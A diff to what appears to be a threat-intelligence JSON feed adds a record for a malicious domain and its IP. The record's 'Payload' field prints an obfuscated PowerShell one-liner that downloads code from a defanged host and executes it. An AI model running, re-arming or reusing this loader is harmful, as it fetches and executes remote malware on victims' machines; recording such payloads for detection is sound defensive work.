@@ -724,5 +724,18 @@
     ],
     "ReportId": "cmxsovryb07l20omlyalxjqe3",
     "ScannedAt": "2026-12-18T07:51:13.209000+00:00"
+  },
+  {
+    "UrlDomain": "parasrealtech.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "185.181.254.33"
+    ],
+    "Related": [],
+    "Payload": "powershell \"$oi=@(3)[0]; $item='';filter _eilr{try{&('Invoke=-Expression'-replace'^([^=]*)=(.*)$','$1$2') $($a={$input}; &('In'+'voke-'+'RestMethod') $(for(){'chueohoe[.]com/h';break})|& $a)}finally{}};@(0)|_eilr\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxssocyi07ml0omlrhvo2c6a",
+    "ScannedAt": "2026-12-18T09:37:25.404000+00:00"
   }
 ]
